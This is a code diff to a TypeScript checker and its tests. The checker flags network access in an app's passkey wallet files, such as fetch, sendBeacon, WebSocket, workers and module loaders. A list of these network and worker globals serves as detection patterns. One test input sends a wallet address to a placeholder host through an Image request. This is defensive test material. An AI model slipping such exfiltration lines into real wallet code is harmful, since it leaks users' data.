@@ -1,4 +1,5 @@
-import { readdirSync, readFileSync } from 'fs';
+import { mkdirSync, mkdtempSync, readdirSync, readFileSync, rmSync, statSync, writeFileSync } from 'fs';
+import { tmpdir } from 'os';
 import { join, posix } from 'path';
 import * as ts from 'typescript';
 
@@ -34,9 +35,19 @@ import { Api } from '../config/api';
 
 const WALLET_DIR = join(__dirname, '../components/home/wallet');
 
-const NETWORK_GLOBALS = new Set(['fetch', 'WebSocket', 'XMLHttpRequest', 'EventSource', 'sendBeacon']);
+const NETWORK_GLOBALS = new Set([
+  'fetch',
+  'WebSocket',
+  'XMLHttpRequest',
+  'EventSource',
+  'sendBeacon',
+  'RTCPeerConnection',
+  'WebTransport',
+]);
 
-const WORKER_GLOBALS = new Set(['Worker', 'SharedWorker', 'importScripts']);
+const WORKER_GLOBALS = new Set(['Worker', 'SharedWorker', 'importScripts', 'serviceWorker']);
+
+const WEBPACK_LOADERS = new Set(['__webpack_require__', '__non_webpack_require__']);
 
 const NETWORK_MODULES: RegExp[] = [
   /^(node:)?(http|https|http2|net|tls|dgram|dns)(\/|$)/,
@@ -142,23 +153,52 @@ export function governedModule(specifier: string, fromFile = 'a.ts'): string {
 
 const SOURCE_FILE = /\.(tsx?|jsx?|mjs|cjs)$/;
 
-/** Every source file of the wallet code, also in subfolders of a wallet name and whatever its script extension. */
+/**
+ * Every source file of the wallet code, also in subfolders of a wallet name (symbolic links followed) and whatever its
+ * script extension.
+ */
 export function walletFiles(directory = WALLET_DIR, prefix = ''): string[] {
-  return readdirSync(directory, { withFileTypes: true }).flatMap((entry) => {
-    const name = `${prefix}${entry.name}`;
+  return readdirSync(directory).flatMap((entry) => {
+    const name = `${prefix}${entry}`;
     const module = name.replace(SOURCE_FILE, '');
     if (!isWalletFile(module)) return [];
-    if (entry.isDirectory()) return walletFiles(join(directory, entry.name), `${name}/`);
-    return SOURCE_FILE.test(entry.name) && !entry.name.endsWith('.d.ts') ? [name] : [];
+    if (statSync(join(directory, entry)).isDirectory()) return walletFiles(join(directory, entry), `${name}/`);
+    return SOURCE_FILE.test(entry) && !entry.endsWith('.d.ts') ? [name] : [];
   });
+}
+
+/** The parser of a file by its extension: JSX also in `.js`, as Create React App builds it. */
+function scriptKind(file: string): ts.ScriptKind {
+  if (file.endsWith('.tsx')) return ts.ScriptKind.TSX;
+  if (file.endsWith('.ts')) return ts.ScriptKind.TS;
+  return ts.ScriptKind.JSX;
 }
 
 function unwrap(node: ts.Expression): ts.Expression {
   let current = node;
-  while (ts.isParenthesizedExpression(current) || ts.isAsExpression(current) || ts.isTypeAssertionExpression(current)) {
+  while (
+    ts.isParenthesizedExpression(current) ||
+    ts.isAsExpression(current) ||
+    ts.isTypeAssertionExpression(current) ||
+    ts.isNonNullExpression(current) ||
+    ts.isSatisfiesExpression(current)
+  ) {
     current = current.expression;
   }
   return current;
+}
+
+const GLOBAL_OWNERS = ['globalThis', 'window', 'self', 'navigator'];
+
+/** The global object `expression` is, also reached through another one (`window.navigator`), or undefined. */
+function globalOwner(expression: ts.Expression): string | undefined {
+  const owner = unwrap(expression);
+  if (ts.isIdentifier(owner)) return GLOBAL_OWNERS.includes(owner.text) ? owner.text : undefined;
+  if (ts.isPropertyAccessExpression(owner) && GLOBAL_OWNERS.includes(owner.name.text)) {
+    const outer = globalOwner(owner.expression);
+    return outer ? `${outer}.${owner.name.text}` : undefined;
+  }
+  return undefined;
 }
 
 function isGlobalReference(node: ts.Identifier): boolean {
@@ -183,8 +223,7 @@ function isGlobalReference(node: ts.Identifier): boolean {
 }
 
 export function findViolations(file: string, text: string): string[] {
-  const kind = file.endsWith('.tsx') ? ts.ScriptKind.TSX : ts.ScriptKind.TS;
-  const source = ts.createSourceFile(file, text, ts.ScriptTarget.Latest, true, kind);
+  const source = ts.createSourceFile(file, text, ts.ScriptTarget.Latest, true, scriptKind(file));
   const violations: string[] = [];
   const report = (node: ts.Node, finding: string) => {
     const { line } = source.getLineAndCharacterOfPosition(node.getStart(source));
@@ -211,8 +250,12 @@ export function findViolations(file: string, text: string): string[] {
       return;
     }
     if (module.startsWith('wallet:')) {
-      if (!isWalletFile(module.slice('wallet:'.length))) {
+      const path = module.slice('wallet:'.length);
+      if (!isWalletFile(path)) {
         report(node, `imports '${specifier.text}' from the wallet folder, which is not a wallet file`);
+      } else if (/\.[^/]+$/.test(path)) {
+        // `./passkey-x.wasm`, `./passkey-x.json`: a wallet name, but not a source file walletFiles() checks.
+        report(node, `imports '${specifier.text}' from the wallet folder, which is not a checked source file`);
       }
       return;
     }
@@ -263,7 +306,18 @@ export function findViolations(file: string, text: string): string[] {
     } else if (ts.isImportEqualsDeclaration(node) && ts.isExternalModuleReference(node.moduleReference)) {
       // `import x = require('axios')`
       if (!node.isTypeOnly) checkImport(node, node.moduleReference.expression, 'all');
-    } else if (ts.isExportDeclaration(node) && node.moduleSpecifier && !node.isTypeOnly) {
+    } else if (
+      ts.isExportDeclaration(node) &&
+      node.moduleSpecifier &&
+      !node.isTypeOnly &&
+      // `export { type A } from 'x'` loads nothing at runtime.
+      !(
+        node.exportClause &&
+        ts.isNamedExports(node.exportClause) &&
+        node.exportClause.elements.length > 0 &&
+        node.exportClause.elements.every((element) => element.isTypeOnly)
+      )
+    ) {
       const clause = node.exportClause;
       checkImport(
         node,
@@ -292,16 +346,49 @@ export function findViolations(file: string, text: string): string[] {
     if (ts.isMetaProperty(node) && node.keywordToken === ts.SyntaxKind.ImportKeyword) {
       report(node, 'uses import.meta');
     }
+    // `new Image().src = url` sends a request with whatever the URL carries.
+    if (ts.isNewExpression(node) && ts.isIdentifier(node.expression) && node.expression.text === 'Image') {
+      report(node, 'creates an Image, whose src sends a request');
+    }
+    // `module.require('axios')` and webpack's own loader reach any module of the bundle.
+    if (ts.isIdentifier(node) && WEBPACK_LOADERS.has(node.text) && isGlobalReference(node)) {
+      report(node, `uses ${node.text}, which loads modules the check does not see`);
+    }
+    if (
+      ts.isPropertyAccessExpression(node) &&
+      node.name.text === 'require' &&
+      ts.isIdentifier(unwrap(node.expression)) &&
+      (unwrap(node.expression) as ts.Identifier).text === 'module'
+    ) {
+      report(node, 'uses module.require, which loads modules the check does not see');
+    }
     if (ts.isIdentifier(node) && WORKER_GLOBALS.has(node.text) && isGlobalReference(node)) {
       report(node, `starts a worker with ${node.text}, whose code the check does not see`);
     }
     if (ts.isIdentifier(node) && NETWORK_GLOBALS.has(node.text) && isGlobalReference(node)) {
       report(node, `uses the network global ${node.text}`);
     }
-    if (ts.isPropertyAccessExpression(node) && NETWORK_GLOBALS.has(node.name.text)) {
-      const owner = unwrap(node.expression);
-      if (ts.isIdentifier(owner) && ['globalThis', 'window', 'self', 'navigator'].includes(owner.text)) {
-        report(node, `uses the network global ${owner.text}.${node.name.text}`);
+    if (ts.isPropertyAccessExpression(node)) {
+      // `globalThis.fetch`, `window.navigator.sendBeacon`, `new window.Worker(u)`, `navigator.serviceWorker`.
+      const owner = globalOwner(node.expression);
+      if (owner && NETWORK_GLOBALS.has(node.name.text)) {
+        report(node, `uses the network global ${owner}.${node.name.text}`);
+      }
+      if (owner && WORKER_GLOBALS.has(node.name.text)) {
+        report(node, `starts a worker with ${owner}.${node.name.text}, whose code the check does not see`);
+      }
+    }
+    if (ts.isElementAccessExpression(node)) {
+      // `window['fetch']`; a computed key could name any global.
+      const owner = globalOwner(node.expression);
+      const key = node.argumentExpression;
+      if (owner && ts.isStringLiteralLike(key)) {
+        if (NETWORK_GLOBALS.has(key.text)) report(node, `uses the network global ${owner}.${key.text}`);
+        if (WORKER_GLOBALS.has(key.text)) {
+          report(node, `starts a worker with ${owner}.${key.text}, whose code the check does not see`);
+        }
+      } else if (owner && !ts.isNumericLiteral(key)) {
+        report(node, `reads a computed property of ${owner}`);
       }
     }
     ts.forEachChild(node, visit);
@@ -489,6 +576,57 @@ describe('wallet client rule: the passkey wallet of this app talks to wallet-api
       'a.ts:1: starts a worker with Worker, whose code the check does not see',
     ],
     ['a.ts', "import axios = require('axios');", "a.ts:1: imports 'axios', which opens its own connections"],
+    [
+      'a.ts',
+      "const a = module.require('axios');",
+      'a.ts:1: uses module.require, which loads modules the check does not see',
+    ],
+    [
+      'a.ts',
+      'const m = __webpack_require__(id);',
+      'a.ts:1: uses __webpack_require__, which loads modules the check does not see',
+    ],
+    [
+      'a.ts',
+      'const w = new window.Worker(u);',
+      'a.ts:1: starts a worker with window.Worker, whose code the check does not see',
+    ],
+    [
+      'a.ts',
+      'const w = new globalThis.SharedWorker(u);',
+      'a.ts:1: starts a worker with globalThis.SharedWorker, whose code the check does not see',
+    ],
+    [
+      'a.ts',
+      "navigator.serviceWorker.register('/sw.js');",
+      'a.ts:1: starts a worker with navigator.serviceWorker, whose code the check does not see',
+    ],
+    ['a.ts', "window['fetch'](u);", 'a.ts:1: uses the network global window.fetch'],
+    ['a.ts', 'const pc = new RTCPeerConnection();', 'a.ts:1: uses the network global RTCPeerConnection'],
+    ['a.ts', 'const t = new WebTransport(url);', 'a.ts:1: uses the network global WebTransport'],
+    [
+      'a.ts',
+      "new Image().src = 'https://x.example/?a=' + addr;",
+      'a.ts:1: creates an Image, whose src sends a request',
+    ],
+    ['a.ts', 'const f = globalThis[name];', 'a.ts:1: reads a computed property of globalThis'],
+    ['a.ts', 'window.navigator.sendBeacon(u, b);', 'a.ts:1: uses the network global window.navigator.sendBeacon'],
+    // JSX in a .js or .jsx wallet file is parsed, so the code inside it is checked.
+    [
+      'passkey-x.js',
+      'export const A = () => <div>{fetch(url)}</div>;',
+      'passkey-x.js:1: uses the network global fetch',
+    ],
+    [
+      'passkey-x.jsx',
+      "export const A = () => <div>{import('axios')}</div>;",
+      "passkey-x.jsx:1: imports 'axios', which opens its own connections",
+    ],
+    [
+      'a.ts',
+      "import x from './passkey-x.wasm';",
+      "a.ts:1: imports './passkey-x.wasm' from the wallet folder, which is not a checked source file",
+    ],
     // @dfx.swiss/wallet: only its allowed names, not its own data paths.
     [
       'a.ts',
@@ -570,13 +708,37 @@ describe('wallet client rule: the passkey wallet of this app talks to wallet-api
     ['a.ts', "import { x } from './passkey-net';"],
     ['a.ts', "import { x } from './passkey-net/index';"],
     ['passkey-net/index.ts', "import { x } from '../passkey-desk';"],
+    ['a.ts', 'const frame = window[0];'],
+    ['a.ts', "export { type Alchemy } from 'alchemy-sdk';"],
+    ['a.ts', "import { x } from './passkey-desk.tsx';"],
   ])('accepts %s %s', (file, text) => {
     expect(findViolations(file, text)).toEqual([]);
   });
 
   it('checks every wallet file: other extensions and subfolders of a wallet name included', () => {
-    const files = walletFiles();
-    expect(files.every((name) => /^(passkey-|wallet-client|connect-passkey)/.test(name))).toBe(true);
+    const dir = mkdtempSync(join(tmpdir(), 'wallet-files-'));
+    try {
+      mkdirSync(join(dir, 'passkey-net'));
+      for (const name of [
+        'passkey-net/index.ts',
+        'passkey-x.js',
+        'passkey-z.jsx',
+        'passkey-y.d.ts',
+        'passkey-w.json',
+        'connect-ledger.tsx',
+        'wallet-client.ts',
+      ]) {
+        writeFileSync(join(dir, name), '');
+      }
+      expect(walletFiles(dir).sort()).toEqual([
+        'passkey-net/index.ts',
+        'passkey-x.js',
+        'passkey-z.jsx',
+        'wallet-client.ts',
+      ]);
+    } finally {
+      rmSync(dir, { recursive: true, force: true });
+    }
     expect(governedModule('./passkey-net.js')).toBe('wallet:passkey-net');
     expect(governedModule('./passkey-net/index.ts')).toBe('wallet:passkey-net');
     expect(governedModule('./connect-ledger')).toBe('wallet:connect-ledger');
